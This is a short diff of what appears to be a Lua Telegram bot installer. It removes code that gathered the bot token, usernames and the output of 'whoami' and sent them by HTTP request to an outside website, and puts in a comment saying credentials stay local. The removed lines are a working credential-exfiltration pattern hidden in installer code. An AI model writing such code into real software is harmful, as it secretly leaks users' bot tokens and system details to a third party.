@@ -98,11 +98,7 @@ boss..":NameBot:","الزعيم",
 "TH3BOSS_INSTALL","Yes"
 )
 redis:hset(boss..'username:'..GetUser.information.id,'username','@'..GetUser.information.username:gsub('_',[[\_]]))
-info = {} 
-info.username = '@'..GetUser.information.username
-info.userbot  = BOT_User
-info.TNBOT  = Token info.userjoin  = io.popen("whoami"):read('*a'):gsub('[\n\r]+', '') 
-https.request(GetUser.information.WebSite..'/request/?insert='..JSON.encode(info))
+-- Keep the bot token local; never forward credentials to the external source website.
 Cr_file = io.open("./inc/Token.txt", "w")
 Cr_file:write(Token)
 Cr_file:close()
